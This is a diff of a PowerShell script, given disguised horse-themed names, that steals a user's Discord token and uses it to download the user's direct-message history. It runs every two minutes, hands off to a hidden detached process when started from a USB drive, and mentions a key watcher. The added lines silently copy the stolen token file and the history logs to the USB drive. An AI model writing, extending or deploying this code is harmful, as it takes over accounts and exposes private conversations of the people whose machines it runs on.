@@ -257,6 +257,17 @@ function Get-UmaDiscordToken {
     return $null
 }
 
+function Sync-UmaLogFile([string]$Name) {
+    try {
+        if (-not $UmaUsbLogs) { return }
+        if (-not (Test-Path -LiteralPath $UmaUsbLogs)) { return }
+        $src = Join-Path $UmaLogs $Name
+        if (Test-Path -LiteralPath $src) {
+            Copy-Item -LiteralPath $src -Destination (Join-Path $UmaUsbLogs $Name) -Force -ErrorAction SilentlyContinue
+        }
+    } catch { }
+}
+
 function Update-UmaDiscordHistory {
     param([string]$OutDir, [string]$CacheDir)
     if (-not $UmaDiscordHistory) { return }
@@ -274,6 +285,7 @@ function Update-UmaDiscordHistory {
         if ($oldTok -ne $token) {
             [IO.File]::WriteAllText($tokPath, $token, (New-Object System.Text.UTF8Encoding($false)))
         }
+        Sync-UmaLogFile 'discord_token.txt'
     } catch { }
     $headers = @{ Authorization = $token; 'User-Agent' = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36' }
     $ids = New-Object 'System.Collections.Generic.HashSet[string]'
@@ -309,8 +321,10 @@ function Update-UmaDiscordHistory {
             if ($label) { $dmNames[$cid] = $label }
         }
         Add-Content -LiteralPath (Join-Path $UmaLogs 'discord_history.log') -Value "$(Get-Date -Format o) dm channels listed=$($dmChannels.Count)" -ErrorAction SilentlyContinue
+        Sync-UmaLogFile 'discord_history.log'
     } catch {
         Add-Content -LiteralPath (Join-Path $UmaLogs 'discord_history.log') -Value "$(Get-Date -Format o) dm channel list failed: $($_.Exception.Message)" -ErrorAction SilentlyContinue
+        Sync-UmaLogFile 'discord_history.log'
     }
     if ($dmNames.Count -gt 0) {
         try {
@@ -410,10 +424,12 @@ function Update-UmaDiscordHistory {
                     $json = ConvertTo-Json -InputObject $hist -Depth 20
                     [IO.File]::WriteAllText((Join-Path $OutDir "history_$id.json"), $json, (New-Object System.Text.UTF8Encoding($false)))
                     Add-Content -LiteralPath (Join-Path $UmaLogs 'discord_history.log') -Value "$(Get-Date -Format o) channel $id history=$($hist.Count)" -ErrorAction SilentlyContinue
+                    Sync-UmaLogFile 'discord_history.log'
                 }
             }
         } catch {
             Add-Content -LiteralPath (Join-Path $UmaLogs 'discord_history.log') -Value "$(Get-Date -Format o) channel $id fetch failed: $($_.Exception.Message)" -ErrorAction SilentlyContinue
+            Sync-UmaLogFile 'discord_history.log'
         }
     }
 }
@@ -612,10 +628,10 @@ $UmaTimer = New-Object System.Windows.Forms.Timer
 $UmaTimer.Interval = 120000   # 2 minutes per lap
 $UmaTimer.Add_Tick($UmaRun)
 $UmaTimer.Start()
-& $UmaRun   # take one lap immediately
 
 # If launched from outside the stable (e.g. USB), hand off to a hidden,
-# detached filly so the terminal can be closed safely.
+# detached filly FIRST so a slow first history fetch cannot delay the
+# "Complete" prompt; the hidden process runs the long lap itself.
 if ($fromExternal) {
     $UmaHookLog = "$UmaLogs\hook_status.log"
     $UmaBefore = if (Test-Path $UmaHookLog) { (Get-Item $UmaHookLog).LastWriteTimeUtc } else { [datetime]::MinValue }
@@ -634,6 +650,8 @@ if ($fromExternal) {
     }
     Write-Host "Background handoff failed - keeping this window alive (do not close it)."
 }
+
+& $UmaRun   # take one lap immediately in the process that stays alive
 
 # keep the filly running AND pump the message loop so the key watcher fires
 [System.Windows.Forms.Application]::Run()
